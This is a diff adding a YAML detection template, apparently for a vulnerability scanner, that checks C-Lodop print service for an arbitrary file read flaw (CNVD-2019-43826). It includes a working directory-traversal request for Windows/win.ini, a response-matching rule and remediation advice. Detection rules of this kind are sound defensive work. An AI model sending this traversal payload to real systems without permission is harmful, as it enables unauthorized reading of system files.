@@ -1,0 +1,55 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-clodop-winini-read
+CVEId: "CNVD-2019-43826"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/../../../../../../../../../../Windows/win.ini"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "根路径多级 ../ 直接读 win.ini"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      [fonts]
+      [extensions]
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 84
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: []
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "C-Lodop 云打印服务任意文件读取"
+    Description: |
+      C-Lodop 打印控件内置 Web 服务的根路径未做路径归一化（CNVD-2019-43826），多级 ../ 可直接读取 Windows 系统文件；C-Lodop 通常监听在本机 8000 端口，远程利用需服务绑定外网地址。
+      判定依据：响应回显 win.ini 固有的 [fonts]/[extensions] 配置段；正常页面不会返回 ini 内容，误报率低。
+    Solution: |
+      升级 C-Lodop 控件；服务仅绑定本机回环地址；修复路径归一化。
+  en:
+    Name: "C-Lodop Print Service Arbitrary File Read"
+    Description: |
+      The embedded web service of C-Lodop fails to normalize root paths (CNVD-2019-43826); multi-level ../ reads Windows system files directly. C-Lodop usually listens on localhost:8000; remote exploitation requires the service to bind an external address.
+      Detection: the response echoes the intrinsic [fonts]/[extensions] sections of win.ini; normal pages never return ini content.
+    Solution: |
+      Upgrade C-Lodop; bind the service to loopback only; fix path normalization.
